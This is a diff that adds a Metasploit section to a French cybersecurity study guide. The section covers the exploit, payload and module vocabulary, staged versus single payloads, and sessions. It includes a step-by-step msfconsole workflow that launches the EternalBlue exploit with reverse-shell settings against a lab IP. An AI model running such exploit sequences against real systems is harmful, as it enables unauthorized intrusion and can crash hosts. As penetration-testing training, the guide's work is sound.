@@ -54,6 +54,7 @@
 | TShark | Analyser un `.pcap` en **ligne de commande** (Wireshark en CLI) : filtres, extraction de champs | Networking : TShark Challenge |
 | John the Ripper | **Cracker des hash** et mots de passe (dictionnaire / brute-force). Jumbo John = version étendue | Cryptography : John the Ripper: The Basics |
 | Responder | Capturer des hash d'authentification Windows (netNTLMv2) en répondant aux requêtes LLMNR / NBT-NS / SMB | Exploitation : Moniker Link |
+| Metasploit | **Framework d'exploitation** le plus utilisé : trouver et lancer des exploits, gérer payloads, sessions et post-exploitation (via `msfconsole`) | Exploitation : Metasploit |
 
 ---
 
@@ -1556,6 +1557,87 @@ john --wordlist=rockyou.txt hash.txt
 - **Remédiation** : appliquer le **patch Microsoft** (Patch Tuesday de février 2024). Sensibiliser les utilisateurs (ne pas cliquer les liens d'emails non sollicités). Filtrer le SMB sortant au pare-feu.
 
 > **En cyber :** exemple parfait d'attaque **credential leak** par email, très basse complexité et fort impact. Le vol de hash netNTLMv2 puis crackage (ou relay) est une technique de base du pentest interne AD. Et note le double regard **offensif + défensif** (YARA, patch), exactement l'état d'esprit AppSec/défense que vise ton cap.
+
+---
+
+#### Metasploit (le framework d'exploitation)
+
+**Définition (entretien) :** Metasploit est **le framework d'exploitation le plus utilisé**. Il couvre toutes les phases d'un pentest : reconnaissance, scan, exploitation, post-exploitation. Deux versions : **Pro** (commerciale, interface graphique) et **Framework** (open-source, ligne de commande), celle qu'on utilise.
+
+**Analogie :** une caisse à outils géante avec des milliers d'exploits prêts à l'emploi, rangés par cible. Tu choisis l'outil (l'exploit), tu règles quelques boutons (les options), tu tires.
+
+**Les 3 mots à ne jamais confondre (entretien) :**
+
+| Terme | Définition |
+|---|---|
+| **Vulnérabilité** | La faille dans le système cible (bug, mauvaise config, erreur de logique) |
+| **Exploit** | Le code qui EXPLOITE la faille (ouvre la porte) |
+| **Payload** | Le code qui S'EXÉCUTE sur la cible APRÈS l'exploit (un shell, une backdoor, une commande) |
+
+**msfconsole** = l'interface principale, le terminal de Metasploit. On la lance avec `msfconsole`.
+
+**Les types de modules :**
+
+| Module | Rôle |
+|---|---|
+| **Exploit** | Profite d'une vulnérabilité |
+| **Payload** | S'exécute sur la cible (shell, backdoor...) |
+| **Auxiliary** | Support : scanners, fuzzers, sniffers (pas d'exploitation directe) |
+| **Encoder** | Encode le payload pour tenter d'échapper à un antivirus (signature) |
+| **Evasion** | Tente activement de contourner l'antivirus |
+| **NOP** | "No Operation", du bourrage pour aligner la taille du payload |
+| **Post** | Post-exploitation (une fois l'accès obtenu) |
+
+**Payloads single vs staged (question piège) :**
+- **Single (inline)** : payload autonome, envoyé en un bloc. Notation avec `_` : `generic/shell_reverse_tcp`.
+- **Staged** : envoie d'abord un petit **stager** qui télécharge ensuite le reste (le **stage**). Notation avec `/` : `windows/x64/shell/reverse_tcp`.
+- Le repère : `_` entre shell et reverse = single ; `/` = staged.
+
+**Le workflow de base (par cœur) :**
+```
+msfconsole                                       # lancer
+search ms17-010                                  # trouver un module (par CVE, nom, plateforme)
+use exploit/windows/smb/ms17_010_eternalblue     # sélectionner (ou use <numéro>)
+show options                                     # voir les paramètres à régler
+set RHOSTS 10.10.10.10                            # régler la cible
+set LHOST <ton_ip>                                # ton IP (pour le reverse shell)
+exploit                                          # lancer (alias : run)
+```
+
+**Les paramètres à connaître :**
+
+| Paramètre | Signification |
+|---|---|
+| `RHOSTS` | Remote host : l'IP de la **cible** (accepte /24, plages, `file:`) |
+| `RPORT` | Remote port : le port de la cible |
+| `LHOST` | Localhost : **ton** IP (machine attaquante) |
+| `LPORT` | Local port : le port d'écoute de ton reverse shell |
+| `PAYLOAD` | Le payload à utiliser |
+| `SESSION` | L'ID d'une session existante (pour les modules post) |
+
+**Régler et le piège du contexte :**
+- `set PARAM valeur` (régler), `unset PARAM` / `unset all` (effacer).
+- `setg PARAM valeur` : régler en **global**, la valeur survit quand tu changes de module (`unsetg` pour l'effacer).
+- **Contexte :** Metasploit fonctionne par contexte. Si tu fais `use` d'un autre module, les paramètres réglés avec `set` (pas `setg`) sont **perdus**. Piège classique.
+
+**Commandes utiles :** `show payloads` (payloads compatibles), `info` (détails du module), `check` (teste si vulnérable **sans** exploiter), `back` (sortir du contexte), `search type:auxiliary telnet` (recherche filtrée).
+
+**Les 5 prompts (savoir où tu es) :**
+
+| Prompt | Où tu es |
+|---|---|
+| `root@ip...:#` | Terminal Linux normal (pas de commandes Metasploit) |
+| `msf6 >` | Console Metasploit, sans contexte |
+| `msf6 exploit(...) >` | Dans le contexte d'un module |
+| `meterpreter >` | Un agent Meterpreter tourne sur la cible |
+| `C:\Windows\system32>` | Un shell **sur la cible** (les commandes s'exécutent là-bas) |
+
+**Les sessions :** une session = un canal de communication ouvert avec la cible après exploitation.
+- `background` (ou Ctrl+Z) : mettre la session en fond, revenir à msfconsole.
+- `sessions` : lister les sessions actives.
+- `sessions -i <numéro>` : reprendre l'interaction avec une session.
+
+> **En cyber :** Metasploit est LE couteau suisse offensif. Le **rank** d'un exploit indique sa fiabilité, mais un "excellent" peut échouer et un "low" réussir. Attention : certains exploits (comme EternalBlue) peuvent **planter la cible** (BSOD), à manier avec précaution même en lab, et jamais hors d'un système autorisé.
 
 ---
 
